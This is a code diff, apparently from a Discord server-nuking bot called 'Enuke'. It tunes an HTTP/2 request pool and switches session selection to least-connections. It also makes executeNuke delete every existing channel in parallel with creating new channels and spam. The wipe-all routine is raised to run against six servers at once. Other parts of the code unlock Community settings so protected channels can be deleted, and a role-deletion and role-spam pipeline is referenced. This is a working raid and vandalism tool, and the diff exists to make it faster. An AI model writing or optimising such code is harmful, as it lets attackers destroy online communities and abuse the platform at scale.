@@ -50,7 +50,7 @@ function resolveDiscordIpv4() {
 }
 
 // Persistent HTTP/2 Multiplexing Pool (HPACK compression + 0-RTT TLS ticket resumption)
-const H2_POOL_SIZE = 12;
+const H2_POOL_SIZE = 16;
 const h2Sessions = [];
 let cachedEnukeTlsSession = null;
 let h2NextIdx = 0;
@@ -119,18 +119,30 @@ function spawnH2Session(hostIp) {
 }
 
 function getReadyH2Session() {
-  for (let checked = 0; checked < h2Sessions.length; ) {
-    const idx = h2NextIdx % h2Sessions.length;
-    const s = h2Sessions[idx];
-    if (s && !s.closed && !s.destroyed) {
-      h2NextIdx = (idx + 1) % h2Sessions.length;
-      return s;
+  // Least-connections selection across all warm multiplexed H2 sessions
+  let best = null;
+  let bestLoad = Infinity;
+  let bestIdx = -1;
+  for (let i = h2Sessions.length - 1; i >= 0; i--) {
+    const s = h2Sessions[i];
+    if (!s || s.closed || s.destroyed) {
+      h2Sessions.splice(i, 1);
     }
-    h2Sessions.splice(idx, 1);
-    if (h2Sessions.length === 0) break;
-    h2NextIdx = idx % h2Sessions.length;
   }
-  return null;
+  if (h2Sessions.length === 0) return null;
+  for (let checked = 0; checked < h2Sessions.length; checked++) {
+    const idx = (h2NextIdx + checked) % h2Sessions.length;
+    const s = h2Sessions[idx];
+    const load = s._inFlight || 0;
+    if (load < bestLoad) {
+      best = s;
+      bestLoad = load;
+      bestIdx = idx;
+      if (load === 0) break;
+    }
+  }
+  if (bestIdx !== -1) h2NextIdx = (bestIdx + 1) % h2Sessions.length;
+  return best;
 }
 
 export async function prewarmEnukeTransport() {
@@ -153,9 +165,11 @@ function h2Burst({ method, path, authHeader, encodedReason, bodyBuf, timeoutMs =
 
   return new Promise((resolve) => {
     let settled = false;
+    session._inFlight = (session._inFlight || 0) + 1;
     const done = (val) => {
       if (settled) return;
       settled = true;
+      session._inFlight = Math.max(0, (session._inFlight || 1) - 1);
       resolve(val);
     };
 
@@ -1423,8 +1437,9 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   let firstCreatedTextChannelId = null;
   let firstCreatedTextChannelObj = null;
 
-  // Pipeline A: Community Unlock -> Channels Delete -> Channel Create -> Ordered Preset+Custom / Webhook Turbo
+  // Pipeline A: Community Unlock -> Delete Existing Channels (runs IN PARALLEL with Create when total <= 480!)
   pipelines.push((async () => {
+    let deletePromise = Promise.resolve();
     if (isWipeMode) {
       const hasCommunity =
         (Array.isArray(guild.features) && guild.features.includes('COMMUNITY')) ||
@@ -1437,52 +1452,62 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
         await guild.channels.fetch().catch(() => null);
       }
       const channels = Array.from(guild.channels.cache.values());
+      const canOverlapCreate = safeChannelCount > 0 && (channels.length + safeChannelCount) <= 480;
       const communityBlocked = [];
 
-      await runWithConcurrency(channels, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
-        try {
-          const outcome = hasToken
-            ? await burstRequest({
-                method: 'DELETE',
-                path: `/api/v10/channels/${channel.id}`,
-                routeKey: `channel_del:${channel.id}`,
-                reason: 'Enuke Sequence'
-              })
-            : await channel.delete('Enuke Sequence').then(() => ({ ok: true }));
-          if (outcome?.ok) {
-            results.channelsDeleted++;
-            notifyProgress();
-          }
-        } catch (err) {
-          if (/community|required/i.test(err?.message || '')) {
-            communityBlocked.push(channel);
-          } else {
-            recordError(err);
-          }
-        }
-      });
-
-      if (communityBlocked.length > 0) {
-        const unlocked = await unlockCommunityIfNeeded();
-        if (unlocked) {
-          await runWithConcurrency(communityBlocked, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
-            try {
-              const outcome = hasToken
-                ? await burstRequest({
-                    method: 'DELETE',
-                    path: `/api/v10/channels/${channel.id}`,
-                    routeKey: `channel_del:${channel.id}`,
-                    reason: 'Enuke Sequence'
-                  })
-                : await channel.delete('Enuke Sequence').then(() => ({ ok: true }));
-              if (outcome?.ok) results.channelsDeleted++;
-            } catch (err) {
+      const runDeletes = async () => {
+        await runWithConcurrency(channels, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
+          try {
+            const outcome = hasToken
+              ? await burstRequest({
+                  method: 'DELETE',
+                  path: `/api/v10/channels/${channel.id}`,
+                  routeKey: `channel_del:${channel.id}`,
+                  reason: 'Enuke Sequence'
+                })
+              : await channel.delete('Enuke Sequence').then(() => ({ ok: true }));
+            if (outcome?.ok) {
+              results.channelsDeleted++;
+              notifyProgress();
+            }
+          } catch (err) {
+            if (/community|required/i.test(err?.message || '')) {
+              communityBlocked.push(channel);
+            } else {
               recordError(err);
             }
-          });
-        } else {
-          for (const _c of communityBlocked) recordError('Channel locked by Community config');
+          }
+        });
+
+        if (communityBlocked.length > 0) {
+          const unlocked = await unlockCommunityIfNeeded();
+          if (unlocked) {
+            await runWithConcurrency(communityBlocked, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
+              try {
+                const outcome = hasToken
+                  ? await burstRequest({
+                      method: 'DELETE',
+                      path: `/api/v10/channels/${channel.id}`,
+                      routeKey: `channel_del:${channel.id}`,
+                      reason: 'Enuke Sequence'
+                    })
+                  : await channel.delete('Enuke Sequence').then(() => ({ ok: true }));
+                if (outcome?.ok) results.channelsDeleted++;
+              } catch (err) {
+                recordError(err);
+              }
+            });
+          } else {
+            for (const _c of communityBlocked) recordError('Channel locked by Community config');
+          }
         }
+      };
+
+      if (canOverlapCreate) {
+        // Safe to delete the pre-existing snapshot concurrently while creating new channels & spamming
+        deletePromise = runDeletes();
+      } else {
+        await runDeletes();
       }
     }
 
@@ -1713,6 +1738,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
         await creatorsPromise;
       }
     }
+    await deletePromise;
   })());
 
   // Pipeline B: Roles Delete -> Role Spam Create
@@ -2263,7 +2289,7 @@ export async function wipeAllServers(client, executor, options = {}) {
   // Pre-warm transport once before the wave
   await prewarmEnukeTransport().catch(() => null);
 
-  const WIPE_ALL_CONCURRENCY = 4; // max parallel guilds
+  const WIPE_ALL_CONCURRENCY = 6; // max parallel guilds
   const summaries = [];
   let cursor = 0;
 
